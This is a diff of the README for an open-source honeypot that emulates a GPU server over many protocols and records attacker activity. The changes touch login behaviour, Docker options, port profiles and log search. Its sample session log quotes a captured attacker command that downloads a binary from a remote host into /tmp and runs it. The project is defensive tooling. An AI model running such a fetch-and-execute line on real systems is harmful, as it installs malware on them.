@@ -1,6 +1,6 @@
 # honeypot
 
-A server that is not there. It poses as a machine with eight of the most sought-after GPUs money can buy, lets anybody in with any password, and writes down what they do.
+A server that is not there. It poses as a machine with eight of the most sought-after GPUs money can buy, lets anybody in with the first password they try, and writes down what they do.
 
 It is one Go program with no dependencies on the host. It speaks SSH, Telnet, HTTP, DNS and several dozen other protocols, from Ollama, Jupyter and the Kubernetes API to Redis, RDP and SIP. Behind them is one pretend machine, whose shell, files, processes and hardware agree with each other wherever you look. All of it is made up as it goes along, in memory: no attacker's command ever runs, and nothing is ever passed on.
 
@@ -33,13 +33,13 @@ Connecting to 198.51.100.40:80... failed: No route to host.
 And on the other side:
 
 ```console
-$ sudo honeypot tail
+$ sudo honeypot sessions 96da8b409e7c3fe8
 12-23 23:52:51  198.51.100.7     ssh        conn.open      to port 22
 12-23 23:52:51  198.51.100.7     ssh        login          root / hunter2  accepted
 12-23 23:52:52  198.51.100.7     ssh        command        uptime
 12-23 23:52:53  198.51.100.7     ssh        command        nvidia-smi
-12-23 23:52:57  198.51.100.7     ssh        file.download  root  hxxp://198.51.100.40/bins/x86_64  .x
 12-23 23:52:54  198.51.100.7     ssh        command        cd /tmp && wget hxxp://198.51.100.40/bins/x86_64 -O .x; chmod 777 .x; ./.x
+12-23 23:52:57  198.51.100.7     ssh        file.download  root  hxxp://198.51.100.40/bins/x86_64  .x
 ```
 
 ## Quick start
@@ -49,7 +49,7 @@ To look round on your own machine, with nothing open to anybody else (this needs
 ```sh
 git clone https://github.com/The-IT-Dept/honeypot && cd honeypot
 make run
-ssh -p 2222 root@127.0.0.1      # in another window, with any password
+ssh -p 2222 root@127.0.0.1      # in another window, with any password; it is the right one from then on
 ```
 
 The dashboard is at <http://127.0.0.1:8099>.
@@ -59,12 +59,14 @@ For the internet, take **a separate machine with nothing else on it**, and read 
 With Docker:
 
 ```sh
-docker run -d --name honeypot --read-only --cap-drop ALL --security-opt no-new-privileges --memory 1600m \
+docker run -d --name honeypot --restart unless-stopped --read-only --cap-drop ALL --security-opt no-new-privileges --memory 1600m \
   -v honeypot-state:/var/lib/honeypot \
-  -p 22:22 -p 23:23 -p 80:80 -p 443:443 -p 8000:8000 -p 8888:8888 -p 11434:11434 \
+  -p 22:22 -p 80:80 -p 443:443 -p 8000:8000 -p 8888:8888 -p 11434:11434 \
   ghcr.io/the-it-dept/honeypot:latest
 docker exec honeypot /honeypot report
 ```
+
+That runs the example configuration, which knows no `public_ip` and shows the dashboard to nobody. [Give it a file of your own](docs/install.md#docker) for both.
 
 With a binary from the [releases](https://github.com/The-IT-Dept/honeypot/releases) and systemd:
 
@@ -100,17 +102,17 @@ sudo install -m 0644 honeypot.service /etc/systemd/system/ && sudo systemctl ena
 
 What it is not:
 
-- **It is not undetectable.** It emulates; it does not run the real thing. The source is public, and somebody who sits down to tell it from a real server will manage. It is made for bots, and for people in a hurry. A single machine with sixty open ports is a sign in itself: run fewer services if you care about that.
+- **It is not undetectable.** It emulates; it does not run the real thing. The source is public, and somebody who sits down to tell it from a real server will manage. It is made for bots, and for people in a hurry. A machine that is a GPU server, a telephone exchange and a Minecraft server at once gives itself away, so by default it opens only the 14 ports that one careless owner might.
 - **It is not a sandbox.** Malware is kept, not run, so you see what it is and not what it would have done next.
 - **It is not proof against its own bugs.** That is why it goes on a machine where a break-in would gain nothing. [SECURITY.md](SECURITY.md) says how to report one.
 
 ## What you get
 
-Events as JSON Lines, terminal recordings, and the files attackers leave, all under size limits; a dashboard on loopback, with Prometheus metrics; and `honeypot report`, `sessions`, `replay` and `tail` for the command line. [docs/logs.md](docs/logs.md) describes them.
+Events as JSON Lines, terminal recordings, and the files attackers leave, all under size limits; a dashboard on loopback, with Prometheus metrics; and `honeypot report`, `sessions`, `replay` and `tail` for the command line. Both search everything that was kept, by address, command, path, prompt, password or hash. [docs/logs.md](docs/logs.md) describes them.
 
 ## Configuration
 
-`honeypot init` writes [an example with every field explained](deploy/honeypot.example.yaml). The ones to look at are `public_ip`, `listeners`, `zones` if you have a domain for it, and `admin`.
+`honeypot init` writes [an example with every field explained](deploy/honeypot.example.yaml), with the listeners of one GPU server turned on. `-profile` adds [groups of others](docs/install.md#which-ports), such as `windows`, `databases` or `industrial`, and `-profile everything` is for collectors. The fields to look at are `public_ip`, `listeners`, `zones` if you have a domain for it, and `admin`.
 
 ## The law, and other people's data
 
